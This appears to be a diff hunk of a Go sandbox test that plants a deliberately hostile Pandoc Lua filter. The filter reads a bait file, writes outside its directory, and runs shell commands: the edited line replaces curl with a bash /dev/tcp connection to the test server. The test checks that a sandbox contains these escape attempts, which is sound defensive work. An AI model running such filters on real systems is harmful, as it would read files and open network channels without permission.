@@ -201,7 +201,7 @@ func TestRealSandbox(t *testing.T) {
 	put(filepath.Join(s.dir, "en/evil.lua"), `function Pandoc(d)
   local f = io.open("`+bait+`"); local a = f and f:read("a") or "NOFILE"
   local w = io.open("`+w.dir+`/written", "w")
-  local p = io.popen("cat `+bait+` 2>&1; /usr/bin/curl -sS -m 5 `+server.URL+`"); local b = p and p:read("a") or "NOSHELL"
+  local p = io.popen("cat `+bait+` 2>&1; /bin/bash -c 'exec 3<>/dev/tcp/`+strings.Replace(strings.TrimPrefix(server.URL, "http://"), ":", "/", 1)+` && echo GET / >&3'"); local b = p and p:read("a") or "NOSHELL"
   pcall(pandoc.mediabag.fetch, "`+server.URL+`/x")
   table.insert(d.blocks, pandoc.Para("FILTER RAN " .. a .. " " .. tostring(w) .. " " .. (b:find("BAITTEXT") and "LEAK" or "nothing")))
   return d
